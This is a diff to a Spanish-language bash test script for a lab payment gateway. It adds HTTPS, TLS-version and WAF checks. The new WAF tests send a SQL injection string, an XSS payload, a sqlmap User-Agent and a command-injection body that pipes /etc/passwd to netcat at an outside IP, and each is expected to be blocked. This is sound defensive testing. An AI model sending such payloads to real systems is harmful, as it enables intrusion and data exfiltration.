@@ -3,7 +3,9 @@
 set -uo pipefail
 cd "$(dirname "$0")/.."
 set -a; . ./.env; set +a
-B=http://localhost:8080; pass=0; fail=0
+B=https://localhost:8443;
+curl() { command curl --cacert certs/ca.pem "$@"; }   # CA del laboratorio
+ pass=0; fail=0
 ok()  { echo "  PASS  $1"; pass=$((pass+1)); }
 bad() { echo "  FAIL  $1"; fail=$((fail+1)); }
 chk() { [ "$2" = "$3" ] && ok "$1" || bad "$1 (esperado $3, obtenido $2)"; }
@@ -29,7 +31,7 @@ chk "return_url a host no registrado (open redirect) -> 422" "$(new "o-$RANDOM$R
 chk "monto negativo -> 422" "$(curl -s -o /dev/null -w %{http_code} -X POST $B/v1/sessions -H "Authorization: Bearer $MERCHANT_1_KEY" -H "Idempotency-Key: n$RANDOM$RANDOM" -H 'Content-Type: application/json' -d '{"reference":"X","amount":-5,"currency":"COP","return_url":"http://merchantsim:9200/r"}')" 422
 
 echo "== Checkout alojado"
-CU=$(echo "$R" | j checkout_url); P=${CU#http://localhost:8080}
+CU=$(echo "$R" | j checkout_url); P=${CU#https://localhost:8443}
 chk "checkout con token valido -> 200" "$(curl -s -o /dev/null -w %{http_code} "$B$P")" 200
 chk "checkout con token manipulado -> sin formulario" "$(curl -s "$B${P%?t=*}?t=0000" | grep -c 'name="pan"')" 0
 H=$(curl -s -D- -o /dev/null "$B$P")
@@ -76,4 +78,17 @@ if [ -z "$IID" ]; then bad "el servicio issuer no esta en ejecucion"; else
   NEW=$(docker compose logs --no-log-prefix issuer 2>&1 | grep '"event":"iso_request"' | tail -n +$((N0+1)))
   echo "$NEW" | grep -q '"mti":"0200".*"response_code":"00"' && ok "la autorizacion paso por el emisor (0200 -> 00, ISO 8583)" || bad "el emisor no registro la autorizacion"
 fi
+echo "== TLS y WAF (entrada publica)"
+chk "TLS 1.3 -> 200" "$(curl -s -o /dev/null -w %{http_code} --tlsv1.3 $B/healthz)" 200
+curl -s -o /dev/null --tls-max 1.1 $B/healthz 2>/dev/null; [ $? -ne 0 ] && ok "TLS 1.1 rechazado" || bad "TLS 1.1 rechazado"
+chk "HTTP redirige a HTTPS (308)" "$(command curl -s -o /dev/null -w %{http_code} http://localhost:8080/v1/sessions)" 308
+chk "SQLi -> 403 (WAF)" "$(curl -s -o /dev/null -w %{http_code} "$B/v1/sessions/x?id=1%27%20OR%20%271%27=%271")" 403
+chk "XSS -> 403 (WAF)" "$(curl -s -o /dev/null -w %{http_code} "$B/v1/sessions/x?q=%3Cscript%3Ealert(1)%3C/script%3E")" 403
+chk "escaner conocido (User-Agent) -> 403" "$(curl -s -o /dev/null -w %{http_code} -A 'sqlmap/1.7' $B/v1/sessions/x)" 403
+chk "inyeccion de comandos en el cuerpo -> 403" "$(curl -s -o /dev/null -w %{http_code} -X POST -H 'Content-Type: application/json' -d '{"reference":"; cat /etc/passwd | nc 1.2.3.4 80"}' $B/v1/sessions)" 403
+chk "TRACE -> 405" "$(curl -s -o /dev/null -w %{http_code} -X TRACE $B/v1/sessions/x)" 405
+chk "sin cabecera Server" "$(curl -sI $B/healthz | grep -ci '^server:')" 0
+curl -s -o /dev/null -H 'X-Forwarded-For: 1.2.3.4' $B/healthz; sleep 1
+chk "X-Forwarded-For falso no se acepta (el edge registra la IP real)" "$(tail -n 5 logs/edge-access.json | grep -c '"src_ip":"1.2.3.4"')" 0
+
 echo; echo "Resultado: $pass OK, $fail fallos"; [ $fail -eq 0 ]
